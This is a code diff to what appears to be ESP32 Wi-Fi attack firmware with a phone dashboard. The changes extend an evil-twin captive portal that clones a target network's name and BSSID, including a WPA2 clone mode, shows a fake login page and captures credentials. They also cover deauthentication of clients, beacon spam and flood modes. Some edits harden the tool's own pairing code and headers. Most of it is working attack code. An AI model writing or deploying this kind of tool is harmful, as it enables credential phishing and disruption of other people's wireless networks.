-        memset(bc.mac, 0xFF, 6);
-        memcpy(bc.ap, gPortalBssid, 6);
-        bc.ch = 0;
-        wifi_tests::sendDeauth(bc);
-        gSent++;
-      }
+    }
+    portalFlushPendingCred();
+    uint32_t dt = millis() - tickStart;
+    if (dt > 200)
+      Serial.printf("[PORTAL] slow loop %lums sta=%u\n", (unsigned long)dt,
+                    (unsigned)gPortalStaCount);
+    static uint32_t lastStat = 0;
+    uint32_t nowLog = millis();
+    if ((uint32_t)(nowLog - lastStat) >= 5000) {
+      lastStat = nowLog;
+      Serial.printf("[PORTAL] join=%u seen=%u vis=%d hits=%u kicks=%lu\n",
+                    (unsigned)gPortalStaCount, (unsigned)gPortalSeenCount,
+                    (int)gVisitorCount, (unsigned)gPortalHits,
+                    (unsigned long)gPortalKicks);
     }
     return;
   }
@@ -1835,11 +2367,34 @@ void tick() {
   ptStep();
 
   if (gScanPending) {
-    int r = WiFi.scanComplete();
-    if (r >= 0) collectScan(r);
-    else if (r == WIFI_SCAN_FAILED) {
+    // Blocking scan (200 ms/channel, ~3 s) is reliable on this board where
+    // the async scan never completes; the HTTP handler already replied.
+    bool ar = WiFi.getAutoReconnect();
+    WiFi.setAutoReconnect(false);
+    WiFi.disconnect(false, false);  // stale STA connect aborts scans
+    int r = WiFi.scanNetworks(false, true, false, 200);
+    WiFi.setAutoReconnect(ar);
+    if (r >= 0) {
+      collectScan(r);
+      gScanErr = "";
+    } else {
       gScanPending = false;
+      gScanCount = 0;
+      gScanErr = "scan failed";
+      esp_wifi_scan_stop();  // scanDelete alone leaves WIFI_SCANNING_BIT set
+      WiFi.scanDelete();
       gMsg = "scan failed";
+    }
+    if (gApOn) {
+      // A blocking scan can leave the radio in STA/AP_STA or on another
+      // channel; bring the control AP back before serving the next request.
+      WiFi.mode(WIFI_AP);
+      esp_wifi_set_channel(gControlCh, WIFI_SECOND_CHAN_NONE);
+      gHopAway = false;
+      gWasBusy = false;
+      gHomeCh = 0;
+      gPeekCh = 0;
+      syncHop();
     }
   }
 
@@ -1960,18 +2515,41 @@ void tick() {
       break;
     }
     case M_BEACON: {
-      static uint32_t last = 0;
-      webHop(140, 40);
-      // During a phone-associated peek the off-channel window is short, so
-      // burst beacons on the peeked channel while it lasts.
-      uint32_t gap = (apBusy() && gHopAway) ? 15u : 90u;
-      if (millis() - last > gap) {
+      static uint32_t last = 0, lastCh = 0;
+      static uint8_t bchIdx = 0;
+      static bool bInit = false;
+      static const uint8_t kBCh[3] = {6, 1, 11};
+      if (!apBusy()) {
+        // No dashboard client: park 2.8 s on 6/1/11 like the device engine
+        // so an iPhone sweep on any of those channels hears the whole set.
+        if (!bInit) {
+          bInit = true;
+          gWasBusy = false;
+          gHopAway = false;
+          gHomeCh = 0;
+          bchIdx = 0;
+          gHop = kBCh[0];
+          esp_wifi_set_channel(kBCh[0], WIFI_SECOND_CHAN_NONE);
+          lastCh = millis();
+        }
+        if (millis() - lastCh >= 2800) {
+          lastCh = millis();
+          bchIdx = (uint8_t)((bchIdx + 1) % 3);
+          gHop = kBCh[bchIdx];
+          esp_wifi_set_channel(gHop, WIFI_SECOND_CHAN_NONE);
+        }
+      } else {
+        bInit = false;
+        // Phone on the control AP: stay on home and only peek briefly.
+        webHop(700, 50);
+      }
+      uint32_t gap = (apBusy() && gHopAway) ? 15u : 5u;
+      if (millis() - last >= gap) {
         last = millis();
         uint8_t live = curChannel();
-        for (int i = 0; i < 6; i++) {
-          sendBeacon(kBait[gBaitIdx % kBaitCount], live);
-          gBaitIdx = (gBaitIdx + 7) % kBaitCount;
-        }
+        const char *nm = kBait[gBaitIdx % 30];
+        for (int i = 0; i < 3; i++) sendBeacon(nm, live);
+        gBaitIdx = (gBaitIdx + 1) % 30;
       }
       break;
     }
@@ -2228,7 +2806,8 @@ pre{margin:0;padding:10px;border-radius:10px;background:#080c11;border:var(--bd)
 <div id="portalTarget" hidden><div class="sel-name" id="portalName"></div><div class="meta" id="portalMeta"></div></div>
 </div>
 <label class="k" for="twin">Page style</label>
-<select id="twin"><option value="0">Same name (exact if open)</option><option value="1">Hidden copy</option><option value="2">Add "Guest" to name</option><option value="3">Clone BSSID (exact copy)</option></select>
+<select id="twin" onchange="syncPortalKey()"><option value="0">Open full clone (exact name + BSSID)</option><option value="2">Open clone (name + _Guest)</option><option value="1">Open clone (zero-width copy)</option><option value="3">Open clone (own BSSID)</option><option value="4">WPA2 exact clone (saved or typed key; OPEN fallback)</option></select>
+<div id="portalKeyWrap" hidden><label class="k" for="portalKey" style="margin-bottom:6px">WPA2 passphrase (optional if saved)</label><input id="portalKey" class="inp" type="password" maxlength="63" placeholder="8-63 chars for target network" autocomplete="off" autocapitalize="off" autocorrect="off" spellcheck="false"></div>
 <button id="portalBtn" class="btn warn big full" onclick="portalMain(this)">Start fake login page</button>
 <p class="fine">Your phone moves to the fake network. Rejoin the clone and open <b>192.168.4.1:8080</b> to return.</p>
 <div class="krow"><span class="k">Visitors (<span id="vCount">0</span>)</span></div>
@@ -2373,7 +2952,7 @@ const SD_RAW='/api/sd/file',SD_DL='/api/sd/raw';
 const $m=$('#main'),memK={};
 const sget=k=>{try{return localStorage.getItem(k)||''}catch(e){return memK[k]||''}};
 const sset=(k,v)=>{memK[k]=v;try{localStorage.setItem(k,v)}catch(e){}};
-let K=sget('cydk'),sel=-1,lastScan=[],inPoll=0,wpsPrev='',barsCache='',tab='scan',tool='menu',credLoaded=0,credCache=[],prevHits=-1,credHits=-1,S={},pairDismissed=0;
+let K=sget('cydk'),sel=-1,lastScan=[],scanErr='',inPoll=0,wpsPrev='',barsCache='',tab='scan',tool='menu',credLoaded=0,credCache=[],prevHits=-1,credHits=-1,S={},pairDismissed=0;
 let toastT,cfRes,cfFocus,pairResolve,pairPromise,passResolve,passPromise,sdPath='',sdParent,sdReady,sdLast,brLast=+sget('cydb')||0;
 const MODE={idle:'Idle',portal:'Fake login page','deauth-all':'Kicking all devices','deauth-ap':'Kicking devices off',beacon:'Fake Wi-Fi names','auth-load':'Auth flood','auth-flood':'Auth flood','probe-load':'Probe flood','probe-flood':'Probe flood','probe-sniff':'Probe sniff','channel-map':'Channel map','deauth-ids':'Deauth watch'};
 const ATK={deauth:['deauth-all'],auth:['auth-load','auth-flood'],probe:['probe-load','probe-flood'],beacon:['beacon']};
@@ -2505,26 +3084,39 @@ function showTool(id){
  if(id!=='fun')stopSnake();
  $m.scrollTop=0;
 }
+function scanFail(m){
+ $('#nets').innerHTML='';$('#netWrap').hidden=1;
+ $('#scanState').innerHTML='<div class="empty err">'+esc(m)+'</div><button class="btn primary sm" type="button" onclick="retryScan()">Retry scan</button>';
+}
+function retryScan(){scan($('#scanBtn'))}
 async function scan(el){
- sel=-1;lastScan=[];renderSel();$('#nets').innerHTML='';$('#netWrap').hidden=1;
+ sel=-1;lastScan=[];scanErr='';renderSel();$('#nets').innerHTML='';$('#netWrap').hidden=1;
  $('#scanState').innerHTML='<div class="loading"><span class="spin"></span>Scanning...</div>';
- busy(el,1)
+ busy(el,1);
  let ok=0;
  try{
   const st=await j('/api/scan?start=1');
-  if(st&&st.ok===false){const em=st.err||'Scan rejected';$('#scanState').innerHTML='<div class="empty err">'+esc(em)+'</div>';toast(em,'err');return}
+  if(st&&st.ok===false)throw new Error(st.err||'Scan could not start');
   let a=[];
-  for(let i=0;i<10&&!(a||[]).length;i++){await new Promise(r=>setTimeout(r,800));a=await j('/api/scan?list=1')}
+  for(let i=0;i<10;i++){
+   await new Promise(r=>setTimeout(r,800));
+   a=await j('/api/scan?list=1');
+   if(a&&a.ok===false)throw new Error(a.err||'Scan failed');
+   if(Array.isArray(a)&&a.length)break;
+  }
   lastScan=Array.isArray(a)?a:[];ok=1;renderNets();
   try{wpsList(await j('/api/wps?list=1'))}catch(e){}
  }catch(e){
-  $('#scanState').innerHTML='<div class="empty err">'+(e&&e.pair?'Pair code needed to scan.':esc((e&&e.message)||'Scan failed'))+'</div>';
-  if(!(e&&e.pair))toast('Scan failed','err');
+  if(e&&e.pair){scanErr='Pair code needed to scan.';scanFail(scanErr)}
+  else{const msg=(e&&e.message)||'Scan failed';scanErr=msg;scanFail(/scan/i.test(msg)?msg.charAt(0).toUpperCase()+msg.slice(1):'Scan failed: '+msg);toast(msg,'err')}
  }finally{busy(el,0);if(el&&ok)el.textContent='Scan again'}
 }
 function renderNets(){
  const a=lastScan,box=$('#nets'),wrap=$('#netWrap'),st=$('#scanState');
- if(!a.length){wrap.hidden=1;box.innerHTML='';st.innerHTML='<div class="empty">No networks found. Move closer and scan again.</div>';renderSel();return}
+ if(!a.length){
+  if(scanErr){scanFail(scanErr);renderSel();return}
+  wrap.hidden=1;box.innerHTML='';st.innerHTML='<div class="empty">No networks found. Move closer and scan again.</div><button class="btn ghost sm" type="button" onclick="retryScan()">Retry scan</button>';renderSel();return;
+ }
  st.innerHTML='';wrap.hidden=0;T('#netCount',a.length+' found');
  box.innerHTML=a.map((n,i)=>`<button class="net${i===sel?' sel':''}" aria-pressed="${i===sel}" onclick="pick(${i})"><span class="nb"><span class="nname">${esc(n.s)}</span><span class="nmeta">2.4G ch ${n.c} &middot; ${n.r} dBm &middot; ${n.o?'OPEN':'WPA'}</span></span><span class="tick" aria-hidden="true">&#10003;</span></button>`).join('');
  renderSel();
@@ -2544,18 +3136,21 @@ async function kickSel(el){
 }
 function renderPortalTarget(s){
  s=s||{};const run=s.mode==='portal',n=selNet();let name='',meta='';
- if(run&&s.portal){name=s.portal;meta='<span class="badge">Running</span>'}else if(n){name=n.s;meta=metaHtml(n)}
+ if(run&&s.portal){name=s.portal;meta='<span class="badge">Running</span><span class="badge'+(s.portalAuth==='wpa2'?'':' open')+'">'+(s.portalAuth==='wpa2'?'WPA2':'OPEN')+'</span>'}else if(n){name=n.s;meta=metaHtml(n)}
  $('#portalTarget').hidden=!name;$('#portalEmpty').hidden=!!name;
  if(name){T('#portalName',name);$('#portalMeta').innerHTML=meta}
  const b=$('#portalBtn');
  if(!b.classList.contains('busy')){b.textContent=run?'Stop fake login page':'Start fake login page';b.className='btn big full '+(run?'danger':'warn');b.disabled=!run&&!n}
 }
+const syncPortalKey=()=>{$('#portalKeyWrap').hidden=$('#twin').value!=='4'};
 const portalMain=el=>S.mode==='portal'?go('/api/portal?on=0',1,el):portalStart(el);
 async function portalStart(el){
  const n=selNet();if(!n){toast('Pick a network in Scan first','err');return}
  const s=$('#twin'),style=s.options[s.selectedIndex].text.toLowerCase();
+ const key=s.value==='4'?$('#portalKey').value:'';
+ if(key.length&&(key.length<8||key.length>63)){toast('WPA2 passphrase must be 8-63 characters','err');return}
  if(!await askConfirm('Start fake login page?','Clones "'+n.s+'" ('+style+'), shows a fake login page and disconnects its clients. Your phone moves to the clone - rejoin it and open 192.168.4.1:8080.','Start','danger'))return;
- await go('/api/portal?on=1&i='+sel+'&t='+s.value,1,el);
+ await go('/api/portal?on=1&i='+sel+'&t='+s.value+(s.value==='4'&&key.length?'&key='+encodeURIComponent(key):''),1,el);
 }
 function bars(n){
  n=n||[];let mx=1,h='';
@@ -2567,6 +3162,7 @@ async function poll(){
  if(inPoll||pairResolve)return;inPoll=1;
  try{
   const s=await j('/api/status');S=s;setLink(1);
+  if(s.apDown){T('#link','AP down');$('#link').className='pill off'}
   const m=s.mode||'idle',pt=s.pt||'idle',ws=s.wps||'off',hits=+s.hits||0,dev=s.dev||[];
   T('#mode',MODE[m]||m);T('#ch',s.ch||'-');T('#frames',s.sent||0);T('#probes',s.probes||0);T('#dProbes',s.probes||0);T('#dSent',s.sent||0);T('#dfr',s.deauth||0);T('#dsc',s.disassoc||0);T('#hits',hits);T('#msg',stateText(s));
   $('#liveDot').className='dot'+(m!=='idle'?' active':'');
@@ -2742,21 +3338,28 @@ poll();setInterval(poll,1200);
 // The AP being up is not authorisation: anyone in radio range can reach the
 // dashboard, so control and private data need the code shown on the panel.
 bool pairOk() {
-  static uint8_t fails = 0;
+  static uint8_t fails = 0, lockLevel = 0;
   static uint32_t lockedUntil = 0;
   if (gPairCode.length() == 0) return false;
-  if (millis() < lockedUntil) return false;
+  if ((int32_t)(millis() - lockedUntil) < 0) return false;
   String k = server.arg("k");
   if (k.length() == 0) k = server.header("X-Pair");
   if (k.length() && k == gPairCode) {
     fails = 0;
+    lockLevel = 0;
     return true;
   }
   if (k.length()) {
-    // Slow down guessing: a 4-digit code is only 9000 values.
+    // Exponential lockout: 8 tries cost 30 s, then 60/120/... up to 15 min.
     if (++fails >= 8) {
       fails = 0;
-      lockedUntil = millis() + 30000;
+      if (lockLevel < 6) lockLevel++;
+      uint32_t secs = 30UL << (lockLevel - 1);
+      if (secs > 900) secs = 900;
+      lockedUntil = millis() + secs * 1000UL;
+      // Lockout burns the guessed code: rotate it and refresh the panel.
+      gPairCode = String(1000 + (esp_random() % 9000));
+      gPairDirty = true;
     }
   }
   return false;
@@ -2771,11 +3374,19 @@ void sdSendRaw(File &f, const String &rel) {
   server.send(200, "application/octet-stream", "");
   static uint8_t buf[1024];
   size_t sent = 0;
-  while (sent < sz && server.client().connected()) {
+  WiFiClient cl = server.client();
+  cl.setTimeout(2);  // bound a stalled/slow reader instead of hanging the loop
+  while (sent < sz && cl.connected()) {
     size_t want = sz - sent > sizeof(buf) ? sizeof(buf) : (sz - sent);
     size_t n = f.read(buf, (uint32_t)want);
     if (!n) break;
-    server.sendContent((const char *)buf, n);
+    size_t off = 0;
+    while (off < n) {
+      size_t w = cl.write(buf + off, n - off);
+      if (!w) { off = n; sent = sz; break; }  // abort on write timeout
+      off += w;
+    }
+    if (sent >= sz) break;
     sent += n;
     yield();
   }
@@ -2792,6 +3403,8 @@ void beginApi() {
   server.collectHeaders(pk, 1);
   server.on("/", HTTP_GET, []() {
     server.sendHeader("Cache-Control", "no-store");
+    server.sendHeader("X-Content-Type-Options", "nosniff");
+    server.sendHeader("Referrer-Policy", "no-referrer");
     server.send_P(200, "text/html", DASH);
   });
 
@@ -2804,6 +3417,7 @@ void beginApi() {
   server.on("/api/status", HTTP_GET, []() {
     if (!pairOk()) { server.send(403, "application/json", "{\"ok\":false}"); return; }
     String j = "{";
+    j.reserve(1024);
     const char *mode = gPortalOn ? "portal"
                        : gMode == M_DEAUTH_ALL ? "deauth-all"
                        : gMode == M_DEAUTH_AP ? "deauth-ap"
@@ -2827,7 +3441,15 @@ void beginApi() {
     }
     j += "],";
     j += "\"portal\":\"" + jsonEscape(gPortalSsid) + "\",";
+    j += "\"portalAuth\":\"" + String(gPortalWpa2 ? "wpa2" : "open") + "\",";
     j += "\"hits\":" + String(gPortalHits) + ",";
+    j += "\"pJoin\":" + String(gPortalStaCount) + ",";
+    j += "\"pSeen\":" + String(gPortalSeenCount) + ",";
+    j += "\"pVis\":" + String(gVisitorCount) + ",";
+    j += "\"pCap\":" + String(gPortalHits) + ",";
+    j += "\"pKick\":" + String((unsigned long)gPortalKicks) + ",";
+    j += "\"pKickOn\":" + String(gPortalKick ? "true" : "false") + ",";
+    j += "\"pLast\":" + String(gLastKick ? (long)((millis() - gLastKick) / 1000) : -1L) + ",";
     j += "\"dev\":[";
     static const char *osName[] = {"?", "android", "ios", "windows", "mac",
                                    "linux"};
@@ -2851,6 +3473,7 @@ void beginApi() {
     j += "\"pwlen\":" + String(readWebPass().length());
     j += ",\"ver\":\"" CYDRA_VERSION "\"";
     j += ",\"fx\":" + String(gFx);
+    j += ",\"apDown\":" + String(gControlApDown ? "true" : "false");
     j += ",\"up\":" + String((uint32_t)(millis() / 1000));
     j += "}";
     server.send(200, "application/json", j);
@@ -2859,7 +3482,11 @@ void beginApi() {
   server.on("/api/scan", HTTP_GET, []() {
     if (!pairOk()) { server.send(403, "application/json", "{\"ok\":false}"); return; }
     if (server.hasArg("start") && gPortalOn) {
-      server.send(200, "application/json", "{\"ok\":false,\"err\":\"portal running\"}");
+      server.send(200, "application/json", "{\"ok\":false,\"err\":\"portal running - stop it first\"}");
+      return;
+    }
+    if (server.hasArg("start") && gScanPending) {
+      server.send(200, "application/json", "{\"ok\":false,\"err\":\"scan already running\"}");
       return;
     }
     if (server.hasArg("start")) {
@@ -2867,14 +3494,15 @@ void beginApi() {
           gWpsState == WPS_RUN)
         stopAll();
       gScanCount = 0;
-      gScanPending = false;
+      gScanErr = "";
       WiFi.scanDelete();
-      int sr = WiFi.scanNetworks(true, true);
-      gScanPending = (sr != WIFI_SCAN_FAILED);
-      if (sr == WIFI_SCAN_FAILED) {
-        server.send(200, "application/json", "{\"ok\":false,\"err\":\"scan failed to start\"}");
-        return;
-      }
+      // Reply at once; tick() runs the blocking scan and the page polls
+      // /api/scan?list=1 (10 x 800 ms window).
+      gScanPending = true;
+    } else if (!gScanPending && gScanErr.length()) {
+      server.send(200, "application/json",
+                  "{\"ok\":false,\"err\":\"" + jsonEscape(gScanErr) + "\"}");
+      return;
     }
     String j = "[";
     for (int i = 0; i < gScanCount; i++) {
@@ -2946,14 +3574,16 @@ void beginApi() {
         server.send(200, "application/json", "{\"ok\":false,\"err\":\"portal running\"}");
         return;
       }
-      stopAll();
-      if (gApOn) WiFi.mode(WIFI_AP_STA);
-      gMode = M_BEACON;
-      gMsg = "beacon test";
+      // Tear down/retune in the control loop after this reply has flushed.
+      gBeaconReq = 1;
+    } else if (gPortalOn) {
+      // Only /api/portal?on=0 or /api/stop may tear down a running portal.
+      server.send(200, "application/json",
+                  "{\"ok\":false,\"err\":\"portal running\"}");
+      return;
     } else {
-      if (gMode == M_BEACON && gApOn) WiFi.mode(WIFI_AP);
-      stopAll();
-      gMsg = "stopped";
+      // Deferred stop so the radio is not retuned under the HTTP response.
+      gBeaconReq = 2;
     }
     server.send(200, "application/json", "{\"ok\":true}");
   });
@@ -3004,11 +3634,13 @@ void beginApi() {
 
   server.on("/api/stop", HTTP_GET, []() {
     if (!pairOk()) { server.send(403, "application/json", "{\"ok\":false}"); return; }
+    gPortalReq = false;
+    gPortalReqKey = "";
     if (gPortalOn) {
       // Flush the reply before the control loop tears the clone AP down.
-      gPortalReq = false;
       gPortalStopReq = true;
     } else {
+      gPortalStopReq = false;
       stopAll();
     }
     gMsg = "stopped";
@@ -3041,11 +3673,26 @@ void beginApi() {
                     "{\"ok\":false,\"err\":\"invalid twin\"}");
         return;
       }
+      twin = (twin < 0 || twin > 4) ? 0 : twin;
+      String pkey;
+      if (server.hasArg("key")) pkey = server.arg("key");
+      if (twin == 4) {
+        // portalStart auto-selects WPA2 when a typed/saved key is valid and
+        // falls back to the open full clone otherwise.
+        if (pkey.length() && !validWpa2Key(pkey)) {
+          server.send(200, "application/json",
+                      "{\"ok\":false,\"err\":\"WPA2 key must be 8-63 printable characters\"}");
+          return;
+        }
+      } else {
+        pkey = "";  // only style 4 takes a manual passphrase
+      }
       // Reply over the current AP first; the control loop flushes the answer
       // and then starts the clone so the dashboard is not cut off mid-request.
       gPortalStopReq = false;
       gPortalReqIdx = i;
-      gPortalReqTwin = (twin < 0 || twin > 3) ? 0 : twin;
+      gPortalReqTwin = twin;
+      gPortalReqKey = pkey;
       gPortalReq = true;
     } else {
       gPortalReq = false;
@@ -3133,6 +3780,9 @@ void beginApi() {
 
   server.on("/api/savedLogins", HTTP_GET, []() {
     if (!pairOk()) { server.send(403, "application/json", "{\"ok\":false}"); return; }
+    server.sendHeader("Cache-Control", "no-store");
+    server.sendHeader("X-Content-Type-Options", "nosniff");
+    server.sendHeader("Referrer-Policy", "no-referrer");
     if (server.arg("clear") == "1") {
       Preferences p;
       bool cleared = false;
@@ -3181,12 +3831,12 @@ void beginApi() {
     if (v < 0) v = 0;
     if (v > 255) v = 255;
     if (v < 24) v = 24;
-    if (gUi) gUi->setBrightness((uint8_t)v);
     Preferences p;
     if (p.begin("cydset", false)) {
       p.putUChar("bright", (uint8_t)v);
       p.end();
     }
+    if (gUi) gUi->setBrightness((uint8_t)v);
     server.send(200, "application/json", "{\"ok\":true}");
   });
 
@@ -3241,6 +3891,7 @@ void beginApi() {
     if (!pairOk()) { server.send(403, "application/json", "{\"ok\":false}"); return; }
     server.sendHeader("Cache-Control", "no-store");
     server.sendHeader("X-Content-Type-Options", "nosniff");
+    server.sendHeader("Referrer-Policy", "no-referrer");
     String rel;
     if (!sdSanitizePath(server.arg("path"), rel, true)) {
       server.send(200, "application/json",
@@ -3324,6 +3975,7 @@ void beginApi() {
     if (!pairOk()) { server.send(403, "application/json", "{\"ok\":false}"); return; }
     server.sendHeader("Cache-Control", "no-store");
     server.sendHeader("X-Content-Type-Options", "nosniff");
+    server.sendHeader("Referrer-Policy", "no-referrer");
     String rel;
     if (!sdSanitizePath(server.arg("path"), rel, false)) {
       server.send(400, "text/plain", "bad path");
@@ -3390,6 +4042,7 @@ void beginApi() {
     if (!pairOk()) { server.send(403, "application/json", "{\"ok\":false}"); return; }
     server.sendHeader("Cache-Control", "no-store");
     server.sendHeader("X-Content-Type-Options", "nosniff");
+    server.sendHeader("Referrer-Policy", "no-referrer");
     String rel;
     if (!sdSanitizePath(server.arg("path"), rel, false)) {
       server.send(400, "text/plain", "bad path");
@@ -3466,11 +4119,7 @@ void control(UI &ui) {
   int W = t.width();
 
   gMode = M_IDLE;
-  gPortalOn = false;
-  gPortalReq = false;
-  gPortalStopReq = false;
-  gScanPending = false;
-  gScanCount = 0;
+  resetPortalRuntime();
   gPt = PT_OFF;
   gPtFail = "";
   portENTER_CRITICAL(&gWpsMux);
@@ -3501,21 +4150,30 @@ void control(UI &ui) {
     ui.footer("TAP = BACK");
     while (!ui.exitRequested(true)) delay(10);
     ui.waitRelease(400);
+    gApOn = false;
+    gPairCode = "";
+    gUi = nullptr;
+    gMode = M_IDLE;
+    resetPortalRuntime();
+    gFx = 0;
+    gFxRestore = false;
+    gControlApDown = true;
     WiFi.mode(WIFI_OFF);
     WiFi.setSleep(ctrlPrevSleep);
     WiFi.setAutoReconnect(ctrlPrevReconn);
-    gUi = nullptr;
     while (digitalRead(0) == LOW) delay(10);
     return;
   }
 
   gApOn = true;
+  gControlApDown = false;
   gHopAway = false;
   gWasBusy = false;
   gHomeCh = 0;
   gPeekCh = 0;
   syncHop();
   gPairCode = String(1000 + (esp_random() % 9000));
+  gPairDirty = false;
   beginApi();
   server.begin();   // every control() visit reopens the listener
 
@@ -3555,47 +4213,100 @@ void control(UI &ui) {
       t.drawString("Portal takes over the AP; control stays on :8080.", 12, 152, 1);
     }
 
-    ui.footer("TAP / BOOT = STOP");
+    ui.footer("BOOT = STOP");
   };
   drawInfo();
 
   uint32_t lastDraw = 0;
-  uint32_t lastTouch = 0;
   bool exitNow = false;
-  while (!exitNow) {
-    // Hot path: answer DNS before and after HTTP, service both servers every
-    // iteration, and do not delay while the portal is live.
-    if (gPortalOn) dns.processNextRequest();
-    if (gPortalOn) portal.handleClient();
-    if (ui.exitRequested()) { exitNow = true; break; }
-    server.handleClient();
-    if (ui.exitRequested()) { exitNow = true; break; }
-    if (gPortalOn) dns.processNextRequest();
-    if (gPortalReq) {
-      gPortalReq = false;
-      server.client().flush();
-      delay(4);
-      portalStart(gPortalReqIdx, gPortalReqTwin);
+  // The dashboard is phone-driven: screen taps/noise must never stop a
+  // running attack or portal. Only BOOT (hardware) exits this screen.
+  int32_t bootLowAt = -1;
+  bool bootFired = false;
+  auto bootExit = [&]() -> bool {
+    if (digitalRead(0) == LOW) {
+      if (bootLowAt < 0) bootLowAt = (int32_t)millis();
+      if (!bootFired && (int32_t)(millis() - bootLowAt) >= 25) {
+        bootFired = true;
+        return true;
+      }
+    } else {
+      bootLowAt = -1;
+      bootFired = false;
     }
+    return false;
+  };
+  auto flushReply = [&]() {
+    WiFiClient c = server.client();
+    if (c && c.connected()) c.flush();
+  };
+  while (!exitNow) {
+    // Service the dashboard first so stop/portal controls are never queued
+    // behind a slow portal socket; FastWebServer bounds both listeners.
+    if (gPortalOn) dns.processNextRequest();
+    if (bootExit()) { exitNow = true; break; }
+    server.handleClient();
+    portalFlushPendingCred();
+    if (bootExit()) { exitNow = true; break; }
+
     if (gPortalStopReq) {
       gPortalStopReq = false;
-      server.client().flush();
+      gPortalReq = false;
+      gPortalReqKey = "";
+      portalFlushPendingCred();
+      flushReply();
       delay(4);
       portalStop();
       stopAll();
     }
+    if (gPortalReq) {
+      gPortalReq = false;
+      flushReply();
+      delay(4);
+      portalStart(gPortalReqIdx, gPortalReqTwin, gPortalReqKey);
+      gPortalReqKey = "";
+    }
+    if (gBeaconReq) {
+      uint8_t req = gBeaconReq;
+      gBeaconReq = 0;
+      flushReply();
+      delay(4);
+      if (req == 1) {
+        stopAll();
+        gHop = 1;
+        gHopAt = millis();
+        if (gApOn) WiFi.mode(WIFI_AP_STA);
+        gMode = M_BEACON;
+        gMsg = "beacon spam";
+      } else {
+        if (gMode == M_BEACON && gApOn) WiFi.mode(WIFI_AP);
+        stopAll();
+        gMsg = "stopped";
+      }
+    }
+    if (gPortalOn) {
+      dns.processNextRequest();
+      portal.handleClient();
+      portalFlushPendingCred();
+    }
+    if (bootExit()) { exitNow = true; break; }
     tick();
-    if (ui.exitRequested()) { exitNow = true; break; }
+    if (bootExit()) { exitNow = true; break; }
 
     if (gFx && !gPortalOn) {
       fxFrame(ui);
-      if (ui.exitRequested()) { exitNow = true; break; }
+      if (bootExit()) { exitNow = true; break; }
       delay(28);
     } else if (gFxRestore) {
       gFxRestore = false;
       drawInfo();
-      if (ui.exitRequested()) { exitNow = true; break; }
+      if (bootExit()) { exitNow = true; break; }
       lastDraw = 0;
+    } else if (gPairDirty) {
+      gPairDirty = false;
+      drawInfo();
+      lastDraw = millis();
+      if (bootExit()) { exitNow = true; break; }
     } else if (millis() - lastDraw > (gPortalOn ? 1500u : 400u)) {
       lastDraw = millis();
       t.fillRect(0, 172, W, 50, C_BG);
@@ -3630,23 +4341,11 @@ void control(UI &ui) {
       t.setTextColor(C_MUTED, C_BG);
       snprintf(b, sizeof(b), "HITS %u", gPortalHits);
       t.drawString(b, 190, 199, 1);
-      if (ui.exitRequested()) { exitNow = true; break; }
+      if (bootExit()) { exitNow = true; break; }
     }
 
-    if (gPortalOn) {
-      // Poll touch at 20 Hz while serving the portal; never block DNS/HTTP.
-      if (millis() - lastTouch >= 50) {
-        lastTouch = millis();
-        if (ui.exitRequested(true)) { exitNow = true; break; }
-      }
-      yield();
-    } else {
-      if (millis() - lastTouch >= 25) {
-        lastTouch = millis();
-        if (ui.exitRequested(true)) { exitNow = true; break; }
-      }
-      delay(2);
-    }
+    if (bootExit()) { exitNow = true; break; }
+    delay(gPortalOn ? 1 : 2);  // feed idle tasks/touch state, keep HTTP snappy
   }
 
   // Drain the held finger and drop the exit latch so it cannot replay as a
@@ -3654,6 +4353,8 @@ void control(UI &ui) {
   ui.waitRelease(400);
   gPortalReq = false;
   gPortalStopReq = false;
+  gBeaconReq = 0;
+  gPortalReqKey = "";
   if (gPortalOn) portalStop();
   stopAll();
   gApOn = false;
